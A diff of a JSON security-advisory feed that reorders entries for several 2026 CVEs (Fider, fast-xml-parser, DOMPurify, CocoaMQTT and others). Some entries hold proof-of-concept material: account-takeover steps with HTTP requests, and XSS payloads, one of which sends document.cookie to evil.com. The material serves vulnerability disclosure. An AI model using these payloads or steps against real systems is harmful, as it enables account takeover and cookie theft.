-        "https://nvd.nist.gov/vuln/detail/CVE-2026-140007",
-        "https://github.com/isaacs/minimatch/commit/d70a7bbc73140bd771daf5c30869b28dbc48929c",
-        "https://github.com/advisories/GHSA-hqmv-qgp3-jx75"
-      ],
-      "patchUrls": [
-        "https://github.com/isaacs/minimatch/commit/d70a7bbc73140bd771daf5c30869b28dbc48929c"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "minimatch",
-          "ge": "11.0.3",
-          "lt": "11.0.8",
-          "id": "CVE-2026-140007",
-          "ghsaId": "GHSA-hqmv-qgp3-jx75",
-          "cve": "CVE-2026-140007",
-          "cwe": "CWE-400",
-          "sev": "medium",
-          "note": "minimatch: Global pattern cache retains large expansions, enabling memory exhaustion"
         }
       ],
       "kev": false,
@@ -26618,6 +26894,43 @@
       "epss": 0.004
     },
     {
+      "id": "CVE-2026-65840",
+      "ghsaId": "GHSA-vxjw-gv4f-vq58",
+      "cve": "CVE-2026-65840",
+      "cwe": "CWE-639",
+      "sev": "critical",
+      "summary": "Fider: Multi-tenant verification-key bypass enables cross-tenant account takeover",
+      "description": "## Summary\n\nIn multi-tenant mode (`HOST_MODE=multi`), an attacker can use an email verification key issued by Tenant A to authenticate as the same email address on Tenant B. This completely bypasses tenant isolation and allows unauthorized account takeover across tenants.\n\n**Single-host deployments (`HOST_MODE=single`, the default) are NOT affected.**\n\n## Affected Component\n\n`app/services/sqlstore/postgres/tenant.go:133` — `getVerificationByKey`\n\n## Vulnerability Details\n\nThe `getVerificationByKey` function queries the `email_verifications` table without filtering by `tenant_id`:\n\n```sql\n-- Vulnerable query (line 133)\nSELECT id, email, name, key, created_at, verified_at, expires_at, kind, user_id, attempts\nFROM email_verifications\nWHERE key = $1 AND kind = $2\nLIMIT 1\n```\n\nThe table's unique index is `(tenant_id, key)` — the same key can theoretically exist across tenants. Without the `tenant_id` filter, the query returns the first matching row regardless of tenant.\n\nSibling queries in the same file correctly scope by `tenant_id`, making this a clear regression from the established secure pattern:\n\n```sql\n-- Secure pattern at line 148\nWHERE tenant_id = $1 AND email = $2 AND code = $3 AND kind = $4\n\n-- Secure pattern at line 182 (setKeyAsVerified)\nWHERE tenant_id = $2 AND key = $3 AND verified_at IS NULL\n```\n\n## Attack Scenario\n\n**Prerequisite:** the attacker only needs an account on any tenant (zero special privilege).\n\n1. Attacker registers on `tenanta.example.com` with `attacker@evil.com`\n2. Attacker requests a sign-in email on `tenanta.example.com` and obtains the verification key from the email\n3. Attacker visits `https://tenantb.example.com/signin/verify?k=<KEY>`\n4. Fider looks up the key without `tenant_id` filtering, finds Tenant A's verification record\n5. Fider authenticates the attacker on **Tenant B** using the email from Tenant A's record\n\n**Consequence:**\n- If `attacker@evil.com` already exists as an administrator on Tenant B → full administrative access is granted\n- If the account does not exist on Tenant B → a new account is silently created under the attacker's email\n\n## Proof of Concept\n\nVerified on a local Docker environment with `HOST_MODE=multi`, `getfider/fider:stable` (commit `d5a80ea5`).\n\n```bash\n# Step 1 — Request sign-in email on Tenant A\nPOST http://tenanta.fider.local/_api/signin\n{\"email\": \"admin-a@test.com\"}\n\n# Step 2 — Extract key from email link (retrieved via MailHog)\nk=Urpoz9ntWfOBgpF72UWklTJUOjyLUhdzOLEvP6G5KVUgyRnc5ioMpwF6NO",
+      "publishedAt": "2026-12-03T17:24:13Z",
+      "updatedAt": "2026-12-03T17:24:14Z",
+      "url": "https://github.com/advisories/GHSA-vxjw-gv4f-vq58",
+      "references": [
+        "https://github.com/getfider/fider/security/advisories/GHSA-vxjw-gv4f-vq58",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-65840",
+        "https://github.com/getfider/fider/commit/ce4f44bb1055d7f6e4a948613c1cfcd5d53126c8",
+        "https://github.com/getfider/fider/releases/tag/v0.36.0",
+        "https://github.com/advisories/GHSA-vxjw-gv4f-vq58"
+      ],
+      "patchUrls": [
+        "https://github.com/getfider/fider/commit/ce4f44bb1055d7f6e4a948613c1cfcd5d53126c8"
+      ],
+      "packages": [
+        {
+          "ecosystem": "go",
+          "name": "github.com/getfider/fider",
+          "lt": "0.36.0",
+          "id": "CVE-2026-65840",
+          "ghsaId": "GHSA-vxjw-gv4f-vq58",
+          "cve": "CVE-2026-65840",
+          "cwe": "CWE-639",
+          "sev": "critical",
+          "note": "Fider: Multi-tenant verification-key bypass enables cross-tenant account takeover"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0039
+    },
+    {
       "id": "CVE-2026-141556",
       "ghsaId": "GHSA-5gvf-7wqf-r4cv",
       "cve": "CVE-2026-141556",
@@ -27452,6 +27765,33 @@
       ],
       "kev": false,
       "epss": 0.0038
+    },
+    {
+      "id": "CVE-2026-30867",
+      "ghsaId": "GHSA-r3fr-7m74-q7g2",
+      "cve": "CVE-2026-30867",
+      "cwe": "CWE-617",
+      "sev": "medium",
+      "summary": "CocoaMQTT: Denial of Service via Reachable Assertion in `PUBLISH` Packet Parsing",
+      "description": "A vulnerability exists in the packet parsing logic of CocoaMQTT that allows an attacker (or a compromised/malicious MQTT broker) to remotely crash the host iOS/macOS/tvOS application.\n\nThe vulnerability is located in `Source/FramePublish.swift` during the extraction of the Topic string from the incoming byte array.\n\nWhen parsing the Variable Header of a `PUBLISH` frame, the library reads the first two bytes to determine the `topicLength`. It then adds this length to the current position (`pos`) and attempts to slice the byte array to extract the string:\n\n```swift\nif let data = NSString(bytes: [UInt8](bytes[2...(pos-1)]), length: Int(len), encoding: String.Encoding.utf8.rawValue) {\n    topic = data as String\n}\n```\n\nIf a packet is received where the Topic Length evaluates to `0` (e.g., `0x00 0x00`), the `len` variable becomes `0`, and `pos` evaluates to `2`.\n\nThe slicing logic dynamically calculates `bytes[2...(2-1)]`, which becomes **`bytes[2...1]`**. Swift's `ClosedRange` operator (`...`) requires the lower bound to be less than or equal to the upper bound. Because 2 is not less than 1, Swift detects an out-of-bounds access attempt and immediately triggers a runtime trap (`Fatal error: Range requires lowerBound <= upperBound`), crashing the host application.\n\nIf an attacker publishes this 4-byte malformed payload to a shared topic with the `RETAIN` flag set to true, the MQTT broker will persist the payload. Any time a vulnerable client connects and subscribes to that topic, the broker will automatically push the malformed packet. The app will instantly crash in the background before the user can even interact with it. This effectively \"bricks\" the mobile application (a persistent DoS) until the retained message is manually wiped from the broker database.",
+      "publishedAt": "2026-04-03T21:33:58Z",
+      "updatedAt": "2026-12-04T17:11:01Z",
+      "url": "https://github.com/advisories/GHSA-r3fr-7m74-q7g2",
+      "references": [
+        "https://github.com/emqx/CocoaMQTT/security/advisories/GHSA-r3fr-7m74-q7g2",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-30867",
+        "https://github.com/emqx/CocoaMQTT/pull/659",
+        "https://github.com/emqx/CocoaMQTT/commit/010bca6f61b97d726252f61641d331a2bf82b338",
+        "https://github.com/emqx/CocoaMQTT/releases/tag/2.2.2",
+        "https://github.com/advisories/GHSA-r3fr-7m74-q7g2"
+      ],
+      "patchUrls": [
+        "https://github.com/emqx/CocoaMQTT/pull/659",
+        "https://github.com/emqx/CocoaMQTT/commit/010bca6f61b97d726252f61641d331a2bf82b338"
+      ],
+      "packages": [],
+      "kev": false,
+      "epss": 0.0037
     },
     {
       "id": "CVE-2026-22178",
@@ -29409,43 +29749,6 @@
           "cwe": "CWE-943",
           "sev": "medium",
           "note": "Laravel: Fluent Rule::exists() and Rule::unique() where() values can be interpreted as reserved predicates instead of literal values"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0033
-    },
-    {
-      "id": "CVE-2026-65840",
-      "ghsaId": "GHSA-vxjw-gv4f-vq58",
-      "cve": "CVE-2026-65840",
-      "cwe": "CWE-639",
-      "sev": "critical",
-      "summary": "Fider: Multi-tenant verification-key bypass enables cross-tenant account takeover",
-      "description": "## Summary\n\nIn multi-tenant mode (`HOST_MODE=multi`), an attacker can use an email verification key issued by Tenant A to authenticate as the same email address on Tenant B. This completely bypasses tenant isolation and allows unauthorized account takeover across tenants.\n\n**Single-host deployments (`HOST_MODE=single`, the default) are NOT affected.**\n\n## Affected Component\n\n`app/services/sqlstore/postgres/tenant.go:133` — `getVerificationByKey`\n\n## Vulnerability Details\n\nThe `getVerificationByKey` function queries the `email_verifications` table without filtering by `tenant_id`:\n\n```sql\n-- Vulnerable query (line 133)\nSELECT id, email, name, key, created_at, verified_at, expires_at, kind, user_id, attempts\nFROM email_verifications\nWHERE key = $1 AND kind = $2\nLIMIT 1\n```\n\nThe table's unique index is `(tenant_id, key)` — the same key can theoretically exist across tenants. Without the `tenant_id` filter, the query returns the first matching row regardless of tenant.\n\nSibling queries in the same file correctly scope by `tenant_id`, making this a clear regression from the established secure pattern:\n\n```sql\n-- Secure pattern at line 148\nWHERE tenant_id = $1 AND email = $2 AND code = $3 AND kind = $4\n\n-- Secure pattern at line 182 (setKeyAsVerified)\nWHERE tenant_id = $2 AND key = $3 AND verified_at IS NULL\n```\n\n## Attack Scenario\n\n**Prerequisite:** the attacker only needs an account on any tenant (zero special privilege).\n\n1. Attacker registers on `tenanta.example.com` with `attacker@evil.com`\n2. Attacker requests a sign-in email on `tenanta.example.com` and obtains the verification key from the email\n3. Attacker visits `https://tenantb.example.com/signin/verify?k=<KEY>`\n4. Fider looks up the key without `tenant_id` filtering, finds Tenant A's verification record\n5. Fider authenticates the attacker on **Tenant B** using the email from Tenant A's record\n\n**Consequence:**\n- If `attacker@evil.com` already exists as an administrator on Tenant B → full administrative access is granted\n- If the account does not exist on Tenant B → a new account is silently created under the attacker's email\n\n## Proof of Concept\n\nVerified on a local Docker environment with `HOST_MODE=multi`, `getfider/fider:stable` (commit `d5a80ea5`).\n\n```bash\n# Step 1 — Request sign-in email on Tenant A\nPOST http://tenanta.fider.local/_api/signin\n{\"email\": \"admin-a@test.com\"}\n\n# Step 2 — Extract key from email link (retrieved via MailHog)\nk=Urpoz9ntWfOBgpF72UWklTJUOjyLUhdzOLEvP6G5KVUgyRnc5ioMpwF6NO",
-      "publishedAt": "2026-12-03T17:24:13Z",
-      "updatedAt": "2026-12-03T17:24:14Z",
-      "url": "https://github.com/advisories/GHSA-vxjw-gv4f-vq58",
-      "references": [
-        "https://github.com/getfider/fider/security/advisories/GHSA-vxjw-gv4f-vq58",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-65840",
-        "https://github.com/getfider/fider/commit/ce4f44bb1055d7f6e4a948613c1cfcd5d53126c8",
-        "https://github.com/getfider/fider/releases/tag/v0.36.0",
-        "https://github.com/advisories/GHSA-vxjw-gv4f-vq58"
-      ],
-      "patchUrls": [
-        "https://github.com/getfider/fider/commit/ce4f44bb1055d7f6e4a948613c1cfcd5d53126c8"
-      ],
-      "packages": [
-        {
-          "ecosystem": "go",
-          "name": "github.com/getfider/fider",
-          "lt": "0.36.0",
-          "id": "CVE-2026-65840",
-          "ghsaId": "GHSA-vxjw-gv4f-vq58",
-          "cve": "CVE-2026-65840",
-          "cwe": "CWE-639",
-          "sev": "critical",
-          "note": "Fider: Multi-tenant verification-key bypass enables cross-tenant account takeover"
         }
       ],
       "kev": false,
@@ -32425,6 +32728,60 @@
       "epss": 0.0027
     },
     {
+      "id": "CVE-2026-91110",
+      "ghsaId": "GHSA-m5w3-5gq7-2crg",
+      "cve": "CVE-2026-91110",
+      "cwe": "CWE-79",
+      "sev": "medium",
+      "summary": "silverstripe/framework allows stored cross-site scripting through control bytes in URL schemes",
+      "description": "### Impact\nThe HTML sanitiser did not remove javascript: URLs preceded by certain control bytes. A CMS author could store content that runs JavaScript in the browser of another user who views it.\n\n### Reported by\nJack Wallace from Bastion Security",
+      "publishedAt": "2026-12-03T22:25:48Z",
+      "updatedAt": "2026-12-03T22:25:49Z",
+      "url": "https://github.com/advisories/GHSA-m5w3-5gq7-2crg",
+      "references": [
+        "https://github.com/silverstripe/silverstripe-framework/security/advisories/GHSA-m5w3-5gq7-2crg",
+        "https://github.com/silverstripe/silverstripe-framework/pull/12038",
+        "https://github.com/silverstripe/silverstripe-framework/commit/dbf965166da909739a197c95b27dd9ee2fde93c9",
+        "https://github.com/FriendsOfPHP/security-advisories/blob/master/silverstripe/framework/CVE-2026-91110.yaml",
+        "https://github.com/silverstripe/silverstripe-framework/releases/tag/6.2.13",
+        "https://github.com/silverstripe/silverstripe-framework/releases/tag/6.3.0",
+        "https://nvd.nist.gov/vuln/detail/cve-2026-91110",
+        "https://www.silverstripe.org/download/security-releases/cve-2026-91110",
+        "https://github.com/advisories/GHSA-m5w3-5gq7-2crg"
+      ],
+      "patchUrls": [
+        "https://github.com/silverstripe/silverstripe-framework/pull/12038",
+        "https://github.com/silverstripe/silverstripe-framework/commit/dbf965166da909739a197c95b27dd9ee2fde93c9"
+      ],
+      "packages": [
+        {
+          "ecosystem": "composer",
+          "name": "silverstripe/framework",
+          "lt": "6.2.13",
+          "id": "CVE-2026-91110",
+          "ghsaId": "GHSA-m5w3-5gq7-2crg",
+          "cve": "CVE-2026-91110",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "silverstripe/framework allows stored cross-site scripting through control bytes in URL schemes"
+        },
+        {
+          "ecosystem": "composer",
+          "name": "silverstripe/framework",
+          "ge": "6.3.0-beta1",
+          "lt": "6.3.0",
+          "id": "CVE-2026-91110",
+          "ghsaId": "GHSA-m5w3-5gq7-2crg",
+          "cve": "CVE-2026-91110",
+          "cwe": "CWE-79",
+          "sev": "medium",
+          "note": "silverstripe/framework allows stored cross-site scripting through control bytes in URL schemes"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0026
+    },
+    {
       "id": "CVE-2026-77132",
       "ghsaId": "GHSA-x5pg-547h-6r2p",
       "cve": "CVE-2026-77132",
@@ -32891,6 +33248,55 @@
       "epss": 0.0025
     },
     {
+      "id": "CVE-2026-41650",
+      "ghsaId": "GHSA-gh4j-gqv2-49f6",
+      "cve": "CVE-2026-41650",
+      "cwe": "CWE-91",
+      "sev": "medium",
+      "summary": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters",
+      "description": "# fast-xml-parser XMLBuilder: Comment and CDATA Injection via Unescaped Delimiters\n\n## Summary\n\nfast-xml-parser v5.5.12 (latest) XMLBuilder does not escape the `-->` sequence in comment content or the `]]>` sequence in CDATA sections when building XML from JavaScript objects. This allows XML injection when user-controlled data flows into comments or CDATA elements, leading to XSS, SOAP injection, or data manipulation.\n\nExisting CVEs for fast-xml-parser cover different issues:\n- CVE-2023-26920: Prototype pollution (parser)\n- CVE-2023-34104: ReDoS (parser)\n- CVE-2026-27942: Stack overflow in XMLBuilder with preserveOrder\n- CVE-2026-25896: Entity encoding bypass via regex in DOCTYPE entities\n\nThis finding covers **unescaped comment/CDATA delimiters in XMLBuilder** - a distinct vulnerability.\n\n## Vulnerable Code\n\n**File**: `src/fxb.js`\n\n```javascript\n// Line 442 - Comment building with NO escaping of -->\nbuildTextValNode(val, key, attrStr, level) {\n    // ...\n    if (key === this.options.commentPropName) {\n        return this.indentate(level) + `<!--${val}-->` + this.newLine;  // VULNERABLE\n    }\n    // ...\n    if (key === this.options.cdataPropName) {\n        return this.indentate(level) + `<![CDATA[${val}]]>` + this.newLine;  // VULNERABLE\n    }\n}\n```\n\nCompare with attribute/text escaping which IS properly handled via `replaceEntitiesValue()`.\n\n## Proof of Concept\n\n### Test 1: Comment Injection (XSS in SVG/HTML context)\n\n```javascript\nimport { XMLBuilder } from 'fast-xml-parser';\n\nconst builder = new XMLBuilder({\n  commentPropName: \"#comment\",\n  format: true,\n  suppressEmptyNode: true\n});\n\nconst xml = {\n  root: {\n    \"#comment\": \"--><script>alert('XSS')</script><!--\",\n    data: \"legitimate content\"\n  }\n};\n\nconsole.log(builder.build(xml));\n```\n\n**Output**:\n```xml\n<root>\n  <!----><script>alert('XSS')</script><!---->\n  <data>legitimate content</data>\n</root>\n```\n\n### Test 2: CDATA Injection (RSS feed)\n\n```javascript\nconst builder = new XMLBuilder({\n  cdataPropName: \"#cdata\",\n  format: true,\n  suppressEmptyNode: true\n});\n\nconst rss = {\n  rss: { channel: { item: {\n    title: \"Article\",\n    description: {\n      \"#cdata\": \"Content]]><script>fetch('https://evil.com/'+document.cookie)</script><![CDATA[more\"\n    }\n  }}}\n};\n\nconsole.log(builder.build(rss));\n```\n\n**Output**:\n```xml\n<rss>\n  <channel>\n    <item>\n      <title>Article</title>\n      <description>\n        <![CDATA[Content]]><script>fetch('https://evil.com/'+document.cookie)</script><![CDATA[more]]>\n      </de",
+      "publishedAt": "2026-04-22T20:04:17Z",
+      "updatedAt": "2026-11-18T00:23:52Z",
+      "url": "https://github.com/advisories/GHSA-gh4j-gqv2-49f6",
+      "references": [
+        "https://github.com/NaturalIntelligence/fast-xml-parser/security/advisories/GHSA-gh4j-gqv2-49f6",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-41650",
+        "https://github.com/NaturalIntelligence/fast-xml-parser/releases/tag/v5.6.0",
+        "https://github.com/NaturalIntelligence/fast-xml-parser/commit/e561c2188607a108a9a8d9b6428902a28aad8fb0",
+        "https://github.com/advisories/GHSA-gh4j-gqv2-49f6"
+      ],
+      "patchUrls": [
+        "https://github.com/NaturalIntelligence/fast-xml-parser/commit/e561c2188607a108a9a8d9b6428902a28aad8fb0"
+      ],
+      "packages": [
+        {
+          "ecosystem": "npm",
+          "name": "fast-xml-parser",
+          "ge": "5.0.0",
+          "lt": "5.7.0",
+          "id": "CVE-2026-41650",
+          "ghsaId": "GHSA-gh4j-gqv2-49f6",
+          "cve": "CVE-2026-41650",
+          "cwe": "CWE-91",
+          "sev": "medium",
+          "note": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters"
+        },
+        {
+          "ecosystem": "npm",
+          "name": "fast-xml-parser",
+          "lt": "4.5.7",
+          "id": "CVE-2026-41650",
+          "ghsaId": "GHSA-gh4j-gqv2-49f6",
+          "cve": "CVE-2026-41650",
+          "cwe": "CWE-91",
+          "sev": "medium",
+          "note": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters"
+        }
+      ],
+      "kev": false,
+      "epss": 0.0025
+    },
+    {
       "id": "CVE-2026-39395",
       "ghsaId": "GHSA-w6c6-c85g-mmv6",
       "cve": "CVE-2026-39395",
@@ -33103,60 +33509,6 @@
       ],
       "kev": false,
       "epss": 0.0025
-    },
-    {
-      "id": "CVE-2026-91110",
-      "ghsaId": "GHSA-m5w3-5gq7-2crg",
-      "cve": "CVE-2026-91110",
-      "cwe": "CWE-79",
-      "sev": "medium",
-      "summary": "silverstripe/framework allows stored cross-site scripting through control bytes in URL schemes",
-      "description": "### Impact\nThe HTML sanitiser did not remove javascript: URLs preceded by certain control bytes. A CMS author could store content that runs JavaScript in the browser of another user who views it.\n\n### Reported by\nJack Wallace from Bastion Security",
-      "publishedAt": "2026-12-03T22:25:48Z",
-      "updatedAt": "2026-12-03T22:25:49Z",
-      "url": "https://github.com/advisories/GHSA-m5w3-5gq7-2crg",
-      "references": [
-        "https://github.com/silverstripe/silverstripe-framework/security/advisories/GHSA-m5w3-5gq7-2crg",
-        "https://github.com/silverstripe/silverstripe-framework/pull/12038",
-        "https://github.com/silverstripe/silverstripe-framework/commit/dbf965166da909739a197c95b27dd9ee2fde93c9",
-        "https://github.com/FriendsOfPHP/security-advisories/blob/master/silverstripe/framework/CVE-2026-91110.yaml",
-        "https://github.com/silverstripe/silverstripe-framework/releases/tag/6.2.13",
-        "https://github.com/silverstripe/silverstripe-framework/releases/tag/6.3.0",
-        "https://nvd.nist.gov/vuln/detail/cve-2026-91110",
-        "https://www.silverstripe.org/download/security-releases/cve-2026-91110",
-        "https://github.com/advisories/GHSA-m5w3-5gq7-2crg"
-      ],
-      "patchUrls": [
-        "https://github.com/silverstripe/silverstripe-framework/pull/12038",
-        "https://github.com/silverstripe/silverstripe-framework/commit/dbf965166da909739a197c95b27dd9ee2fde93c9"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "silverstripe/framework",
-          "lt": "6.2.13",
-          "id": "CVE-2026-91110",
-          "ghsaId": "GHSA-m5w3-5gq7-2crg",
-          "cve": "CVE-2026-91110",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "silverstripe/framework allows stored cross-site scripting through control bytes in URL schemes"
-        },
-        {
-          "ecosystem": "composer",
-          "name": "silverstripe/framework",
-          "ge": "6.3.0-beta1",
-          "lt": "6.3.0",
-          "id": "CVE-2026-91110",
-          "ghsaId": "GHSA-m5w3-5gq7-2crg",
-          "cve": "CVE-2026-91110",
-          "cwe": "CWE-79",
-          "sev": "medium",
-          "note": "silverstripe/framework allows stored cross-site scripting through control bytes in URL schemes"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0024
     },
     {
       "id": "CVE-2026-121949",
@@ -33520,55 +33872,6 @@
           "cwe": "CWE-532",
           "sev": "medium",
           "note": "cassandra-jdbc-wrapper: Authentication Token Exposed in Logs"
-        }
-      ],
-      "kev": false,
-      "epss": 0.0024
-    },
-    {
-      "id": "CVE-2026-41650",
-      "ghsaId": "GHSA-gh4j-gqv2-49f6",
-      "cve": "CVE-2026-41650",
-      "cwe": "CWE-91",
-      "sev": "medium",
-      "summary": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters",
-      "description": "# fast-xml-parser XMLBuilder: Comment and CDATA Injection via Unescaped Delimiters\n\n## Summary\n\nfast-xml-parser v5.5.12 (latest) XMLBuilder does not escape the `-->` sequence in comment content or the `]]>` sequence in CDATA sections when building XML from JavaScript objects. This allows XML injection when user-controlled data flows into comments or CDATA elements, leading to XSS, SOAP injection, or data manipulation.\n\nExisting CVEs for fast-xml-parser cover different issues:\n- CVE-2023-26920: Prototype pollution (parser)\n- CVE-2023-34104: ReDoS (parser)\n- CVE-2026-27942: Stack overflow in XMLBuilder with preserveOrder\n- CVE-2026-25896: Entity encoding bypass via regex in DOCTYPE entities\n\nThis finding covers **unescaped comment/CDATA delimiters in XMLBuilder** - a distinct vulnerability.\n\n## Vulnerable Code\n\n**File**: `src/fxb.js`\n\n```javascript\n// Line 442 - Comment building with NO escaping of -->\nbuildTextValNode(val, key, attrStr, level) {\n    // ...\n    if (key === this.options.commentPropName) {\n        return this.indentate(level) + `<!--${val}-->` + this.newLine;  // VULNERABLE\n    }\n    // ...\n    if (key === this.options.cdataPropName) {\n        return this.indentate(level) + `<![CDATA[${val}]]>` + this.newLine;  // VULNERABLE\n    }\n}\n```\n\nCompare with attribute/text escaping which IS properly handled via `replaceEntitiesValue()`.\n\n## Proof of Concept\n\n### Test 1: Comment Injection (XSS in SVG/HTML context)\n\n```javascript\nimport { XMLBuilder } from 'fast-xml-parser';\n\nconst builder = new XMLBuilder({\n  commentPropName: \"#comment\",\n  format: true,\n  suppressEmptyNode: true\n});\n\nconst xml = {\n  root: {\n    \"#comment\": \"--><script>alert('XSS')</script><!--\",\n    data: \"legitimate content\"\n  }\n};\n\nconsole.log(builder.build(xml));\n```\n\n**Output**:\n```xml\n<root>\n  <!----><script>alert('XSS')</script><!---->\n  <data>legitimate content</data>\n</root>\n```\n\n### Test 2: CDATA Injection (RSS feed)\n\n```javascript\nconst builder = new XMLBuilder({\n  cdataPropName: \"#cdata\",\n  format: true,\n  suppressEmptyNode: true\n});\n\nconst rss = {\n  rss: { channel: { item: {\n    title: \"Article\",\n    description: {\n      \"#cdata\": \"Content]]><script>fetch('https://evil.com/'+document.cookie)</script><![CDATA[more\"\n    }\n  }}}\n};\n\nconsole.log(builder.build(rss));\n```\n\n**Output**:\n```xml\n<rss>\n  <channel>\n    <item>\n      <title>Article</title>\n      <description>\n        <![CDATA[Content]]><script>fetch('https://evil.com/'+document.cookie)</script><![CDATA[more]]>\n      </de",
-      "publishedAt": "2026-04-22T20:04:17Z",
-      "updatedAt": "2026-11-18T00:23:52Z",
-      "url": "https://github.com/advisories/GHSA-gh4j-gqv2-49f6",
-      "references": [
-        "https://github.com/NaturalIntelligence/fast-xml-parser/security/advisories/GHSA-gh4j-gqv2-49f6",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-41650",
-        "https://github.com/NaturalIntelligence/fast-xml-parser/releases/tag/v5.6.0",
-        "https://github.com/NaturalIntelligence/fast-xml-parser/commit/e561c2188607a108a9a8d9b6428902a28aad8fb0",
-        "https://github.com/advisories/GHSA-gh4j-gqv2-49f6"
-      ],
-      "patchUrls": [
-        "https://github.com/NaturalIntelligence/fast-xml-parser/commit/e561c2188607a108a9a8d9b6428902a28aad8fb0"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "fast-xml-parser",
-          "ge": "5.0.0",
-          "lt": "5.7.0",
-          "id": "CVE-2026-41650",
-          "ghsaId": "GHSA-gh4j-gqv2-49f6",
-          "cve": "CVE-2026-41650",
-          "cwe": "CWE-91",
-          "sev": "medium",
-          "note": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "fast-xml-parser",
-          "lt": "4.5.7",
-          "id": "CVE-2026-41650",
-          "ghsaId": "GHSA-gh4j-gqv2-49f6",
-          "cve": "CVE-2026-41650",
-          "cwe": "CWE-91",
-          "sev": "medium",
-          "note": "fast-xml-parser XMLBuilder: XML Comment and CDATA Injection via Unescaped Delimiters"
         }
       ],
       "kev": false,
@@ -36264,6 +36567,33 @@
       "epss": 0.0019
     },
     {
+      "id": "CVE-2026-64785",
+      "ghsaId": "GHSA-q3g2-m552-3r9c",
+      "cve": "CVE-2026-64785",
+      "cwe": "CWE-113",
+      "sev": "medium",
+      "summary": "swift-nio-http2: Missing CR/LF/NUL validation in header values",
+      "description": "## Summary\n\nSwiftNIO HTTP/2 was missing validation on inbound HEADERS frames that let\nCR, LF, NUL, SP and other control characters reach an HTTP/1.1 backend\nthrough NIOHTTP2's HTTP/2-to-HTTP/1 codec, enabling HTTP request smuggling\nor response splitting.\n\n## Impact\n\nTwo related gaps in inbound header validation, against any application\nusing HTTP2ToHTTP1Codec (or HTTP2FramePayloadToHTTP1Codec) to front an\nHTTP/1.1 backend:\n\nRegular header field values were only checked against a forbidden-name\nlist (connection, transfer-encoding, proxy-connection, keep-alive,\nupgrade); the value itself was never inspected. An attacker-controlled\nregular header field value containing CR or LF passed validation and, once\nserialized as `name: value CRLF` by the codec, terminated the field early\nand injected extra header lines into the outbound HTTP/1.1 message.\n\nPseudo-header values (`:path` in particular) were only checked against\nCR, LF and NUL. A `:path` value containing SP serializes into the\nrequest-target of `METHOD SP request-target SP HTTP-version CRLF`, so a\nvalue like `/a HTTP/1.1` produces `GET /a HTTP/1.1 HTTP/1.1` — a\nparser-differential request line depending on whether a downstream reader\ntakes the first or last SP-delimited token as the version.\n\nNeither of these is reachable on a stock pipeline: NIOHTTP1's outbound\nvalidator (`enableOutboundHeaderValidation`, on by default) already rejects\nthese characters on write. The exposure is pipelines that skip outbound\nvalidation, or any code that reads validated-looking `HTTPRequestHead.headers`\nand forwards the values on trusting that HTTP/2 already checked them.\n\n## Fix\n\nFixed in 48bfd90 and 45bdf67.\n\n## Mitigation\n\nUpgrade to 1.45.0",
+      "publishedAt": "2026-07-24T21:52:10Z",
+      "updatedAt": "2026-12-04T17:03:41Z",
+      "url": "https://github.com/advisories/GHSA-q3g2-m552-3r9c",
+      "references": [
+        "https://github.com/apple/swift-nio-http2/security/advisories/GHSA-q3g2-m552-3r9c",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-64785",
+        "https://github.com/apple/swift-nio-http2/commit/45bdf670248be5f16ec0340e125dca285536f0fb",
+        "https://github.com/apple/swift-nio-http2/commit/48bfd9067d7d1d15c4789440127a0cf36222ea43",
+        "https://github.com/apple/swift-nio-http2/releases/tag/1.45.0",
+        "https://github.com/advisories/GHSA-q3g2-m552-3r9c"
+      ],
+      "patchUrls": [
+        "https://github.com/apple/swift-nio-http2/commit/45bdf670248be5f16ec0340e125dca285536f0fb",
+        "https://github.com/apple/swift-nio-http2/commit/48bfd9067d7d1d15c4789440127a0cf36222ea43"
+      ],
+      "packages": [],
+      "kev": false,
+      "epss": 0.0018
+    },
+    {
       "id": "CVE-2026-76090",
       "ghsaId": "GHSA-gpcc-36pq-8qxr",
       "cve": "CVE-2026-76090",
@@ -37793,45 +38123,6 @@
       "epss": 0.0007
     },
     {
-      "id": "CVE-2026-144292",
-      "ghsaId": "GHSA-hrxw-jjj6-2g2j",
-      "cve": "CVE-2026-144292",
-      "cwe": "CWE-79",
-      "sev": "high",
-      "summary": "DOMPurify SAFE_FOR_TEMPLATES bypass: nested <form> makes a template expression reassemble when sanitized output is reparsed",
-      "description": "### Summary\n\nWith `SAFE_FOR_TEMPLATES: true`, DOMPurify 3.4.18 returns a string that contains no `{{` or `}}`, yet becomes a live `{{…}}` expression as soon as it is assigned to `innerHTML`. A template engine that compiles that DOM (verified with Vue 3 in-DOM templates and AngularJS 1.8.3) evaluates the attacker's expression, giving arbitrary JavaScript execution.\n\nThe attacker controls only the markup passed to `sanitize()`. The only configuration required is `SAFE_FOR_TEMPLATES: true`, which is a protective option used for its documented purpose.\n\nReproduced on DOMPurify 3.4.18 (npm `latest`) in Chromium 156, Firefox 157 and WebKit 27.2. The plain `{{…}}` case is still scrubbed correctly, so this is a gap in the existing protection.\n\n### Details\n\nSAFE_FOR_TEMPLATES is enforced in two places in `src/purify.ts`, and neither accounts for how the returned string is parsed a second time by the consumer.\n\n1. Per text node, during the walk (around line 2122):\n\n   ```ts\n   /* Sanitize element content to be template-safe */\n   if (SAFE_FOR_TEMPLATES && currentNode.nodeType === NODE_TYPE.text) {\n     const content = _stripTemplateExpressions(currentNode.textContent);\n     ...\n   ```\n\n2. After serialization, a tree scrub that only runs when the serialized output contains a marker (around line 